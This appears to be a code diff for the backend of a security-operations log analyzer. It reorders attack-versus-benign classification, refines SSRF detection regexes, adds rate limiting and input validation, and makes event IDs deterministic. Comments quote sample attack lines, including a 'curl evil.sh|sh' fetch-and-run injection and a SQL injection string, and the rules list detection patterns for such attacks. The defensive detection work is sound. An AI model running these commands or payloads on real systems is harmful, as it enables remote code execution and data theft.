@@ -26,6 +26,9 @@ import {
   formatInquiryMessage,
   sendTelegramMessage,
 } from './services/telegramNotifier.ts';
+// [F06] 결정론적 상관분석/점수 엔진은 프론트엔드(src/lib)와 단일 소스를 공유한다.
+import { stableHashHex } from '../src/lib/killChain.ts';
+import { computeIngestionEventScore } from '../src/lib/riskScore.ts';
 
 const GEMINI_MODEL = process.env.GEMINI_MODEL || 'gemini-4-hydrogen';
 
@@ -78,27 +81,15 @@ interface LineClassification {
 }
 
 /**
- * GEMINI_API_KEY가 없거나 Gemini 호출이 실패할 때 사용하는 결정론적 폴백.
- * Sigma 사전매칭이 없는 라인에 대해서만 최소 시그니처로 분류한다.
+ * [F03 수정] 공격 시그니처 규칙 — 정상(BENIGN) 판정보다 "먼저" 평가한다.
+ *
+ * 기존 구현은 정상 패턴(헬스체크 경로, "200 OK" 접미)을 먼저 확인했기 때문에
+ * `GET /?q=union select password from users 200 OK`, `GET /health?x=;curl evil.sh|sh`
+ * 같은 공격 페이로드가 정상으로 오분류되어 억제되는 탐지 우회가 발생했다.
+ * 이제 공격 규칙을 먼저 평가하고, 정상 판정은 공격 시그니처가 전혀 없는
+ * 순수 헬스체크/정적 경로(쿼리스트링 없음)에만 최소한으로 적용한다.
  */
 function heuristicClassify(line: string, lineIndex: number): LineClassification {
-  if (
-    /GET\s+\/(healthz|health|readyz|livez|metrics|static\/|favicon\.ico|robots\.txt)\b/i.test(line) ||
-    /\b(200|204)\s+OK\b\s*$/i.test(line)
-  ) {
-    return {
-      lineIndex,
-      attackId: 'BENIGN',
-      tacticId: '',
-      capecId: '',
-      cweId: '',
-      confidence: 90,
-      baseSeverityScore: 1.0,
-      isBlockedOrSingleScan: true,
-      reasoningKo: '정상 헬스체크/정적 리소스 패턴으로 판정되어 오탐 억제 대상입니다.',
-    };
-  }
-
   const rules: Array<Omit<LineClassification, 'lineIndex' | 'isBlockedOrSingleScan'> & { pattern: RegExp }> = [
     {
       pattern: /union\s+select|or\s+['"]?1['"]?\s*=\s*['"]?1|sleep\s*\(|benchmark\s*\(/i,
@@ -131,7 +122,21 @@ function heuristicClassify(line: string, lineIndex: number): LineClassification 
       reasoningKo: '상위 디렉터리 탈출/민감 파일 경로가 탐지되어 경로 순회로 분류됨.',
     },
     {
-      pattern: /169\.254\.169\.254|localhost|127\.0\.0\.1|gopher:\/\//i,
+      // [F04 수정] SSRF: 내부 IP/호스트명 문자열 단독은 공격 근거가 되지 않는다.
+      // 기존 규칙은 `localhost`, `127.0.0.1` 문자열만으로도 SSRF로 분류했기 때문에
+      // "ERROR db connect 127.0.0.1:5432 timeout" 같은 정상 DB 오류 로그가
+      // 오탐으로 공격 분류된 사례가 있었다. 이제 다음 경우에만 SSRF로 분류한다:
+      // 1) 클라우드 메타데이터 엔드포인트(169.254.169.254, metadata.google.internal,
+      //    EC2 IMDS latest/meta-data 경로) 직접 접근
+      // 2) gopher:// 등 위험 프로토콜 스킴 사용
+      // 3) URL 파라미터 컨텍스트에서 내부 호스트(localhost/127.0.0.1/[::1]/0.0.0.0)
+      //    가 참조된 경우
+      // [위험 저감] 파라미터 이름 허용목록을 확장한다. 커스텀 이름(next/continue/
+      // target_url 등)으로 내부 호스트가 지목되는 변형을 놓치지 않도록
+      // commonly-used 파라미터 별칭을 함께 검사하되, 파라미터 키가 실제로
+      // 내부 호스트를 "값으로" 가질 때만 오탐 없이 탐지한다.
+      pattern:
+        /169\.254\.169\.254|metadata\.google\.internal|latest\/meta-data|gopher:\/\/|(?:[?&;]\s*|\b(?:redirect_uri|redirect_url|redirect_to|redirect|returnUrl|return_url|returnTo|return_to|next|continue|goto|destination|dest|target|target_url|source_url|src_url|callback|callback_url|webhook|webhook_url|url|uri|src|href|image|img|icon|feed|proxy|fetch|load|site|page|view|folder|window|manifest|file|document|path|endpoint|api|api_url)\b\s*[=:]\s*)['"]?(?:https?:\/\/)?(?:localhost|127\.0\.0\.1|\[::1\]|0\.0\.0\.0)(?::\d{1,5})?(?=[\s'"&;,)\/]|$)/i,
       attackId: 'T1190',
       tacticId: 'TA0001',
       capecId: 'CAPEC-664',
@@ -181,16 +186,41 @@ function heuristicClassify(line: string, lineIndex: number): LineClassification 
       };
     }
   }
+  // [F03 수정] 공격 시그니처가 전혀 없는 경우에만 정상(BENIGN) 판정을 적용한다.
+  // 쿼리스트링이 있는 요청은 파라미터에 공격 페이로드가 숨겨질 수 있으므로
+  // 정상 판정 대상에서 제외한다(예: "GET /health?x=;curl evil.sh|sh"는 탐지 대상).
+  const hasQueryString = line.includes('?');
+  if (
+    !hasQueryString &&
+    /GET\s+\/(healthz|health|readyz|livez|metrics|static\/|favicon\.ico|robots\.txt)\b/i.test(line)
+  ) {
+    return {
+      lineIndex,
+      attackId: 'BENIGN',
+      tacticId: '',
+      capecId: '',
+      cweId: '',
+      confidence: 90,
+      baseSeverityScore: 1.0,
+      isBlockedOrSingleScan: true,
+      reasoningKo: '정상 헬스체크/정적 리소스 패턴으로 판정되어 오탐 억제 대상입니다.',
+    };
+  }
+
+  // [F04 수정] 근거가 없으면 임의의 ATT&CK 기법(T1595)·CAPEC·CWE를 덮어씌우던
+  // 기본값을 제거하고 UNKNOWN으로 반환한다. UNKNOWN은 위험도 점수와 킬체인
+  // 형성에서 제외되면서도 검토 목록에 노출되어 분석가가 직접 판단한다.
   return {
     lineIndex,
-    attackId: 'T1595',
-    tacticId: 'TA0043',
-    capecId: 'CAPEC-300',
-    cweId: 'CWE-200',
-    confidence: 35,
-    baseSeverityScore: 3.0,
-    isBlockedOrSingleScan: true,
-    reasoningKo: '시그니처 미매칭: 정찰/스캐닝 기본 매핑으로 표시하며 분석가 검토가 필요함.',
+    attackId: 'UNKNOWN',
+    tacticId: 'UNKNOWN',
+    capecId: 'UNKNOWN',
+    cweId: 'UNKNOWN',
+    confidence: 0,
+    baseSeverityScore: 0,
+    isBlockedOrSingleScan: false,
+    reasoningKo:
+      '시그니처 미매칭: 공격 근거가 없어 UNKNOWN으로 반환했습니다. 위험도 점수와 킬체인 형성에서 제외되며 분석가 검토 목록에 노출됩니다.',
   };
 }
 
@@ -449,6 +479,96 @@ export function buildLocalMappingCandidates(techniqueId: string): {
 export function createApiApp(): Express {
   const app = express();
 
+  // [F02 수정] 전역 API 레이트리밋 — 모든 /api 경로에 IP 기준 슬라이딩 윈도우를 적용한다.
+  // 한도/윈도우는 환경변수(API_RATE_LIMIT_MAX, API_RATE_LIMIT_WINDOW_MS)로 조정 가능하다.
+  //
+  // [위험 저감] 카운트 저장소 2단계:
+  // 1) UPSTASH_REDIS_REST_URL/UPSTASH_REDIS_REST_TOKEN 이 설정되면 공유 Redis(REST)로
+  //   집계를 수행한다. Serverless처럼 인스턴스가 수평 확장되는 환경(Vercel)에서도
+  //    인스턴스 간 카운트가 공유되어 메모리 카운터 우회가 차단된다.
+  //    (신규 의존성 없음 — Upstash REST는 표준 fetch로 호출한다.)
+  // 2) 미설정 시 종전처럼 프로세스 메모리로 폴백한다. 이 경우 Vercel에서는
+  //    인스턴스별 독립 카운트가 될 수 있으므로, Vercel WAF(Firewall) Rate Limiting
+  //    규칙(경로 /api/*, IP당 분당 Nreq, 429 응답)을 함께 적용하는 것을 권장한다.
+  const RATE_LIMIT_WINDOW_MS = Number(process.env.API_RATE_LIMIT_WINDOW_MS ?? 60_000);
+  const RATE_LIMIT_MAX = Number(process.env.API_RATE_LIMIT_MAX ?? 200);
+  const UPSTASH_REDIS_REST_URL = process.env.UPSTASH_REDIS_REST_URL ?? '';
+  const UPSTASH_REDIS_REST_TOKEN = process.env.UPSTASH_REDIS_REST_TOKEN ?? '';
+  const useSharedRedisRateLimit = Boolean(UPSTASH_REDIS_REST_URL && UPSTASH_REDIS_REST_TOKEN);
+
+  /**
+   * Upstash Redis REST 파이프라인으로 INCR+PEXPIRE를 원자적으로 수행한다.
+   * 반환값: 증가 후 카운트. 실패 시 null → 호출부에서 메모리 폴백으로 전환.
+   */
+  async function sharedRedisIncrement(clientIp: string): Promise<number | null> {
+    try {
+      const key = `tg-secops:ratelimit:${clientIp}`;
+      const resp = await fetch(UPSTASH_REDIS_REST_URL, {
+        method: 'POST',
+        headers: {
+          authorization: `Bearer ${UPSTASH_REDIS_REST_TOKEN}`,
+          'content-type': 'application/json',
+        },
+        body: JSON.stringify([
+          ['INCR', key],
+          ['PEXPIRE', key, String(RATE_LIMIT_WINDOW_MS)],
+        ]),
+      });
+      if (!resp.ok) {
+        console.warn(`[rate-limit] Upstash 응답 오류(HTTP ${resp.status}) — 메모리 카운터로 폴백`);
+        return null;
+      }
+      const data = (await resp.json()) as Array<{ result?: number }>;
+      const count = Array.isArray(data) ? data[0]?.result : undefined;
+      return typeof count === 'number' ? count : null;
+    } catch (err) {
+      console.warn('[rate-limit] Upstash 호출 실패 — 메모리 카운터로 폴백:', err);
+      return null;
+    }
+  }
+
+  const apiRateBuckets = new Map<string, number[]>();
+
+  /** 메모리 슬라이딩 윈도우 카운터. 반환값: 현재 윈도우 내 요청 수(증가 후). */
+  function memoryRateLimitIncrement(clientIp: string): number {
+    const now = Date.now();
+    const recent = (apiRateBuckets.get(clientIp) ?? []).filter(
+      (at) => now - at < RATE_LIMIT_WINDOW_MS
+    );
+    recent.push(now);
+    // 메모리 누수 방지: 버킷 수가 임계치를 크게 넘으면 만료 항목을 정리한다.
+    if (apiRateBuckets.size > 10_000) {
+      for (const [ip, hits] of apiRateBuckets) {
+        const alive = hits.filter((at) => now - at < RATE_LIMIT_WINDOW_MS);
+        if (alive.length === 0) apiRateBuckets.delete(ip);
+        else apiRateBuckets.set(ip, alive);
+      }
+    }
+    apiRateBuckets.set(clientIp, recent);
+    return recent.length;
+  }
+
+  app.use('/api', async (req, res, next) => {
+    const forwarded = req.headers['x-forwarded-for'];
+    const forwardedIp = Array.isArray(forwarded) ? forwarded[0] : forwarded;
+    const clientIp = forwardedIp?.split(',')[0]?.trim() || req.ip || 'unknown';
+
+    let currentCount: number;
+    if (useSharedRedisRateLimit) {
+      const sharedCount = await sharedRedisIncrement(clientIp);
+      // 공유 Redis 실패 시 가용성 우선 원칙으로 메모리 카운터로 폴백한다(페일오픈).
+      currentCount = sharedCount ?? memoryRateLimitIncrement(clientIp);
+    } else {
+      currentCount = memoryRateLimitIncrement(clientIp);
+    }
+
+    if (currentCount > RATE_LIMIT_MAX) {
+      res.status(429).json({ error: 'API 호출 한도를 초과했습니다. 잠시 후 다시 시도하세요.' });
+      return;
+    }
+    next();
+  });
+
   app.use(express.json({ limit: '2mb' }));
 
   app.get('/api/health', (_req, res) => {
@@ -686,7 +806,40 @@ ${safeArchitectureText}
 
       let rawItems: RawItemWithConfig[] = [];
 
+      // [F05 수정] connectorEntries 입력 스키마 검증.
+      // 기존 구현은 rawLogs가 없는 항목이 들어오면 entry.rawLogs가 undefined가 되어
+      // parseFormatLines 내부에서 TypeError(500)를 던졌다. 이제 경계에서 스키마를
+      // 검증하고 400과 구체적 오류 메시지를 반환한다.
+      if (connectorEntries !== undefined && !Array.isArray(connectorEntries)) {
+        res.status(400).json({ error: 'connectorEntries는 배열이어야 합니다.' });
+        return;
+      }
+
       if (Array.isArray(connectorEntries) && connectorEntries.length > 0) {
+        for (const entry of connectorEntries) {
+          if (!entry || typeof entry !== 'object') {
+            res.status(400).json({ error: 'connectorEntries 항목은 객체여야 합니다.' });
+            return;
+          }
+          if (typeof entry.rawLogs !== 'string' || entry.rawLogs.trim().length === 0) {
+            res.status(400).json({
+              error: `connectorEntries[${String(connectorEntries.indexOf(entry))}]: rawLogs는 비어 있지 않은 문자열이어야 합니다.`,
+            });
+            return;
+          }
+          if (typeof entry.sourceType !== 'string' || entry.sourceType.trim().length === 0) {
+            res.status(400).json({ error: 'connectorEntries: sourceType이 필요합니다.' });
+            return;
+          }
+          if (typeof entry.deviceCategory !== 'string' || entry.deviceCategory.trim().length === 0) {
+            res.status(400).json({ error: 'connectorEntries: deviceCategory가 필요합니다.' });
+            return;
+          }
+          if (typeof entry.fileFormat !== 'string' || entry.fileFormat.trim().length === 0) {
+            res.status(400).json({ error: 'connectorEntries: fileFormat이 필요합니다.' });
+            return;
+          }
+        }
         for (const entry of connectorEntries) {
           const extracted = parseFormatLines(entry.rawLogs, entry.fileFormat);
           for (const line of extracted) {
@@ -700,7 +853,7 @@ ${safeArchitectureText}
           }
         }
       } else {
-        if (!rawLogs || !rawLogs.trim()) {
+        if (typeof rawLogs !== 'string' || !rawLogs.trim()) {
           res.status(400).json({ error: '수집 및 분석할 로그 데이터를 입력하거나 파일을 업로드하세요.' });
           return;
         }
@@ -710,7 +863,11 @@ ${safeArchitectureText}
         }));
       }
 
-      rawItems = rawItems.slice(0, 25);
+      // [F05 수정] 한도 초과 시 조용히 잘라내던(slice) 것을 제외 줄 수로 안내한다.
+      const ANALYZE_LINE_LIMIT = 25;
+      const totalRawLineCount = rawItems.length;
+      rawItems = rawItems.slice(0, ANALYZE_LINE_LIMIT);
+      const excludedLineCount = Math.max(0, totalRawLineCount - rawItems.length);
       if (rawItems.length === 0) {
         res.status(400).json({ error: '유효한 로그 라인이 추출되지 않았습니다.' });
         return;
@@ -718,6 +875,15 @@ ${safeArchitectureText}
 
       // 외부 LLM 및 UI로 전달되는 모든 로그 라인의 PII를 먼저 마스킹한다.
       rawItems = rawItems.map((item) => ({ ...item, line: maskPII(item.line) }));
+
+      // [F06] 입력 순서 의존 제거: 마스킹 후 라인 내용 해시로 정렬된 결정론적
+      // 처리 순서를 고정한다. 같은 로그 집합을 어떤 순서로 업로드하든(재분석 포함)
+      // 동일한 이벤트 ID·점수·합성 타임스탬프가 동일한 순서로 도출된다.
+      rawItems = [...rawItems].sort((a, b) => {
+        const ka = stableHashHex(`${a.line}|${a.connectorId ?? ''}`);
+        const kb = stableHashHex(`${b.line}|${b.connectorId ?? ''}`);
+        return ka < kb ? -1 : ka > kb ? 1 : 0;
+      });
 
       // Line-level heterogeneous routing + deterministic Sigma match
       const preparedLines = rawItems.map((rawItem) => {
@@ -831,12 +997,14 @@ ${preparedLines
         llmResults = preparedLines.map((item, idx) => {
           const sigma = item.sigmaRule;
           const heuristic = heuristicClassify(item.line, idx + 1);
-          // 정상 헬스체크/정적 리소스는 Sigma 매칭보다 우선해 오탐을 억제한다.
-          if (heuristic.attackId === 'BENIGN') return heuristic;
+          // [F03 수정] 공격 근거(Sigma 시그니처)가 있으면 정상(BENIGN) 판정보다
+          // 우선한다. 기존 구현은 BENIGN이 Sigma보다 먼저 평가되어 공격 로그가
+          // 정상으로 흡수되는 탐지 우회가 있었다.
           if (sigma) {
             const tacticId =
               ATTACK_TECHNIQUES.find((technique) => technique.id === sigma.attackId)?.tacticId ??
-              'TA0001';
+              // [F04 수정] 전술을 특정할 수 없으면 임의의 TA0001 대신 UNKNOWN.
+              'UNKNOWN';
             return {
               lineIndex: idx + 1,
               attackId: sigma.attackId,
@@ -849,15 +1017,31 @@ ${preparedLines
               reasoningKo: `Sigma 시그니처(${sigma.title}) 단독 매칭: Gemini 없이 로컬 룰로 분류함.`,
             };
           }
+          // BENIGN은 이제 공격 시그니처가 없는 순수 헬스체크 경로에만 반환된다.
           return heuristic;
         });
       }
 
       const batchId = `BATCH-${randomUUID().slice(0, 8).toUpperCase()}`;
+      // [F04 수정] UNKNOWN 전술은 킬체인 집계에 포함하지 않는다.
       const uniqueTacticsInBatch = new Set(
-        llmResults.map((r) => r.tacticId).filter(Boolean)
+        llmResults.map((r) => r.tacticId).filter((tactic) => Boolean(tactic) && tactic !== 'UNKNOWN')
       );
       const isBatchKillChain = uniqueTacticsInBatch.size >= 2;
+
+      // [F06] idx 의존 제거: 빈도 계수는 배열 순번이 아니라 배치 내 동일
+      // (공격자 IP, 대상 자산, Sigma 룰) 튜플의 출현 횟수와 이력 빈도
+      // (existingFrequency)로 결정한다 — 입력 순서와 무관하다.
+      const batchTupleCounts = new Map<string, number>();
+      for (const item of preparedLines) {
+        const tupleKey = `${item.attackerIp}|${item.targetAssetId}|${item.sigmaRule?.id ?? ''}`;
+        batchTupleCounts.set(tupleKey, (batchTupleCounts.get(tupleKey) ?? 0) + 1);
+      }
+      const priorOccurrences = Math.max(0, Math.floor(existingFrequency) - 1);
+
+      // [F06] 이벤트 ID는 라인 내용+커넥터+확정 시각의 해시로 결정론적으로 생성한다.
+      // 완전 동일 라인이 여러 건이면 결정론적 정렬 순서 기준 출현 번호를 접미사로 붙인다.
+      const eventIdOccurrences = new Map<string, number>();
 
       const startMs = periodStart ? Date.parse(periodStart) : NaN;
       const endMs = periodEnd ? Date.parse(periodEnd) : NaN;
@@ -867,16 +1051,44 @@ ${preparedLines
         const sigma = item.sigmaRule;
         const llm = llmResults.find((r) => r.lineIndex === idx + 1) ?? llmResults[idx];
         const isBenign = llm?.attackId === 'BENIGN';
+        // [F04 수정] 기존 구현은 분류 근거가 없으면 T1190/TA0001/CAPEC-66/CWE-89를
+        // 임의 기본값으로 덮어썼다. 이제 근거가 없으면 UNKNOWN을 유지한다.
+        const resolvedAttackId = isBenign ? '' : llm?.attackId || sigma?.attackId || 'UNKNOWN';
+        const isUnknown = resolvedAttackId === 'UNKNOWN';
 
         const baseSeverity = isBenign
           ? 1.0
-          : Math.max(1, Math.min(10, Number(llm?.baseSeverityScore || (sigma ? 7.5 : 5.5))));
-        const freqFactor = 1 + Math.min(existingFrequency + idx, 5) * 0.06;
-        const assetRiskScore = Number((baseSeverity * freqFactor).toFixed(1));
+          : isUnknown
+            ? // [F04 수정] UNKNOWN은 심각도 0 — 위험도 점수 기여를 차단한다.
+              0
+            : Math.max(1, Math.min(10, Number(llm?.baseSeverityScore || (sigma ? 7.5 : 5.5))));
 
+        // [F06] 빈도 계수: (배치 내 동일 튜플 출현 횟수 - 1) + 이력 빈도.
+        // 기존 구현은 existingFrequency + idx(배열 순번)를 사용해 입력 순서가
+        // 바뀌면 점수가 달라졌다. 이제 순서와 무관한 내용 기반으로만 결정된다.
+        const tupleKey = `${item.attackerIp}|${item.targetAssetId}|${sigma?.id ?? ''}`;
+        const tupleOccurrences = batchTupleCounts.get(tupleKey) ?? 1;
+        const freqFactor = 1 + Math.min(tupleOccurrences - 1 + priorOccurrences, 5) * 0.06;
+
+        // [F06 통합] 신뢰도를 먼저 확정한다(아래 confidence 필드와 동일 값).
+        const resolvedConfidence = isBenign ? 90 : isUnknown ? 0 : llm?.confidence ?? (sigma ? 95 : 82);
+
+        // [F06 통합] assetRiskScore는 단일 점수 엔진(computeIngestionEventScore)으로
+        // 산출한다 — 프론트엔드 riskScore.ts / XAI riskExplainer.ts와 같은 수식:
+        // baseSeverity×2.5 × 신뢰도 × 응답코드 가중치 × 자산 가중치 (시간 감쇠 제외,
+        // 감쇠는 조회 시 조직 위험도 엔진이 적용). 기존 공식(baseSeverity×freqFactor)은
+        // 응답코드/신뢰도를 반영하지 못하고 idx에 의존한다는 결함이 있었다.
+        const assetRiskScore = computeIngestionEventScore({
+          baseSeverity,
+          confidence: resolvedConfidence,
+          rawLog: item.line,
+        });
+
+        // [F04 수정] UNKNOWN은 억제하지 않고 검토 목록에 노출한다.
         const suppressedAsNoise =
           isBenign ||
-          (!isBatchKillChain &&
+          (!isUnknown &&
+            !isBatchKillChain &&
             preparedLines.length === 1 &&
             (Boolean(llm?.isBlockedOrSingleScan) || /404|403|WAF-BLOCKED/i.test(item.line)));
 
@@ -892,6 +1104,8 @@ ${preparedLines
 
         let resolvedTimestamp = item.inferred.extractedTimestamp;
         if (!resolvedTimestamp) {
+          // [F06] 합성 타임스탬프의 ratio는 정렬된 결정론적 순서 기준 idx이므로
+          // 입력 순서가 바뀌어도 각 라인에 동일한 시각이 배정된다.
           if (hasValidPeriod && collectionMode !== 'realtime') {
             const ratio = preparedLines.length > 1 ? idx / (preparedLines.length - 1) : 0.5;
             resolvedTimestamp = new Date(startMs + Math.round((endMs - startMs) * ratio)).toISOString();
@@ -900,8 +1114,17 @@ ${preparedLines
           }
         }
 
+        // [F06] 이벤트 ID는 순수하게 입력 내용(라인+커넥터)의 해시로 결정론적으로
+        // 생성한다. 합성 타임스탬프(시각 의존)를 ID 재료에 포함하지 않아
+        // 재분석 시에도 동일한 ID가 유지된다. 완전 동일 라인이 여러 건이면
+        // 결정론적 정렬 기준 출현 번호를 접미사로 붙인다.
+        const baseEventId = `EVT-${stableHashHex(`${item.line}|${item.connectorId ?? ''}`).slice(0, 8).toUpperCase()}`;
+        const idOccurrence = eventIdOccurrences.get(baseEventId) ?? 0;
+        eventIdOccurrences.set(baseEventId, idOccurrence + 1);
+        const eventId = idOccurrence > 0 ? `${baseEventId}-${idOccurrence + 1}` : baseEventId;
+
         return {
-          id: `EVT-${randomUUID().slice(0, 8).toUpperCase()}-${idx + 1}`,
+          id: eventId,
           timestamp: resolvedTimestamp,
           sourceType: item.inferred.sourceType,
           deviceCategory: item.inferred.deviceCategory,
@@ -915,13 +1138,15 @@ ${preparedLines
           dstPort: item.targetPort || undefined,
           sourceIp: item.attackerIp,
           rawLog: item.line,
-          attackId: isBenign ? '' : llm?.attackId || sigma?.attackId || 'T1190',
-          tacticId: isBenign ? '' : llm?.tacticId || 'TA0001',
-          capecId: isBenign ? '' : llm?.capecId || sigma?.capecId || 'CAPEC-66',
-          cweId: isBenign ? '' : llm?.cweId || sigma?.cweId || 'CWE-89',
+          // [F04 수정] 임의 기본값(T1190/TA0001/CAPEC-66/CWE-89) 제거 —
+          // 근거가 없으면 UNKNOWN을 그대로 반환한다.
+          attackId: resolvedAttackId,
+          tacticId: isBenign ? '' : llm?.tacticId || 'UNKNOWN',
+          capecId: isBenign ? '' : llm?.capecId || sigma?.capecId || 'UNKNOWN',
+          cweId: isBenign ? '' : llm?.cweId || sigma?.cweId || 'UNKNOWN',
           matchedBy,
           sigmaRuleId: sigma?.id,
-          confidence: isBenign ? 90 : llm?.confidence ?? (sigma ? 95 : 82),
+          confidence: resolvedConfidence,
           baseSeverityScore: baseSeverity,
           assetRiskScore,
           suppressedAsNoise,
@@ -930,9 +1155,13 @@ ${preparedLines
             : suppressedAsNoise
               ? '단일 저신호/차단 이벤트이며 연쇄 킬체인이 형성되지 않아 알림 피로도 방지 정책으로 억제됨'
               : undefined,
+          // [F06] 서버는 최종 흐름 판정을 하지 않는다 — (테넌트+공격자 IP+대상 자산)
+          // 키와 시간 창 기반의 최종 killChainId는 프론트엔드 상관분석 엔진
+          // (src/lib/killChain.ts)이 결정론적으로 부여한다. 서버는 재분석 시에도
+          // 동일한 조인 키 시드(KCG-...)만 결정론적으로 제공한다.
           killChainId:
-            isBatchKillChain && !isBenign
-              ? `KC-${randomUUID().slice(0, 8).toUpperCase()}`
+            isBatchKillChain && !isBenign && !isUnknown
+              ? `KCG-${stableHashHex(`${item.attackerIp}|${item.targetAssetId}`).slice(0, 10).toUpperCase()}`
               : undefined,
           reasoningKo: llm?.reasoningKo || sigma?.descriptionKo || '이기종 로그 시맨틱 분류 완료',
         };
@@ -961,7 +1190,19 @@ ${preparedLines
         connectorSummary: connectorIds.length > 0 ? connectorIds.join(', ') : undefined,
       };
 
-      res.json({ events, batchSummary, isBatchKillChain, usedFallback });
+      res.json({
+        events,
+        batchSummary,
+        isBatchKillChain,
+        usedFallback,
+        // [F05 수정] 한도를 초과해 제외된 줄 수와 안내 문구를 클라이언트에 반환한다.
+        // 프론트엔드(LogCollectionView)는 이 값을 배너로 표시한다.
+        excludedLineCount,
+        lineLimitNotice:
+          excludedLineCount > 0
+            ? `분석 한도(${ANALYZE_LINE_LIMIT}줄)를 초과하여 ${excludedLineCount}줄이 제외되었습니다. 로그를 나누어 다시 업로드하세요.`
+            : undefined,
+      });
     } catch (err) {
       const { status, message } = formatGeminiError(err);
       res.status(status).json({ error: message });
@@ -1133,7 +1374,20 @@ ${capecCatalog}
   });
 
   // 위험도 임계치 알림 → Telegram 전송 (토큰은 서버 환경변수만 사용, 클라이언트 토큰 무시)
+  // [F02+F06 위험 저감] "기본 허용"이 아닌 "기본 차단(allowlist)" 방식이다:
+  // - 프로덕션(NODE_ENV=production)에서는 관리자 인증(F07) 전까지 항상 404.
+  // - 비프로덕션에서도 NOTIFY_TELEGRAM_ENABLED=true 를 명시적으로 설정한
+  //   경우에만 활성화된다. Vercel처럼 NODE_ENV가 설정되지 않을 수 있는 환경에서
+  //   기본값(미설정)으로 열리지 않도록 2중 게이트를 거친다.
   app.post('/api/notify/telegram', async (req, res) => {
+    const notifyEnabled =
+      process.env.NODE_ENV !== 'production' &&
+      (process.env.NOTIFY_TELEGRAM_ENABLED ?? '').trim().toLowerCase() === 'true';
+    if (!notifyEnabled) {
+      console.warn('[notify/telegram] 인증 전/미활성 상태에서 알림 API 접근 시도 차단:', req.ip);
+      res.status(404).json({ error: '존재하지 않는 API 경로입니다.' });
+      return;
+    }
     const tenantId = req.headers['x-tenant-id'];
     if (typeof tenantId !== 'string' || tenantId.length === 0 || tenantId.length > 64) {
       res.status(400).json({ ok: false, error: 'x-tenant-id 헤더가 필요합니다.' });
@@ -1167,6 +1421,20 @@ ${capecCatalog}
   });
 
   app.use((err: unknown, _req: express.Request, res: express.Response, _next: express.NextFunction) => {
+    // [F05 수정] 잘못된 JSON 본문은 express.json()이 SyntaxError(entity.parse.failed)를
+    // 던진다. 기존 구현은 이를 500으로 처리했으므로 400 클라이언트 오류로 반환한다.
+    const isParseError =
+      err instanceof SyntaxError ||
+      (typeof err === 'object' &&
+        err !== null &&
+        ((err as { type?: unknown }).type === 'entity.parse.failed' ||
+          (err as { status?: unknown }).status === 400 ||
+          (err as { statusCode?: unknown }).statusCode === 400));
+    if (isParseError) {
+      if (res.headersSent) return;
+      res.status(400).json({ error: 'JSON 본문 형식이 올바르지 않습니다.' });
+      return;
+    }
     console.error('[ThreatGraph SecOps] unhandled error:', err);
     if (res.headersSent) return;
     res.status(500).json({ error: 'Internal Server Error' });
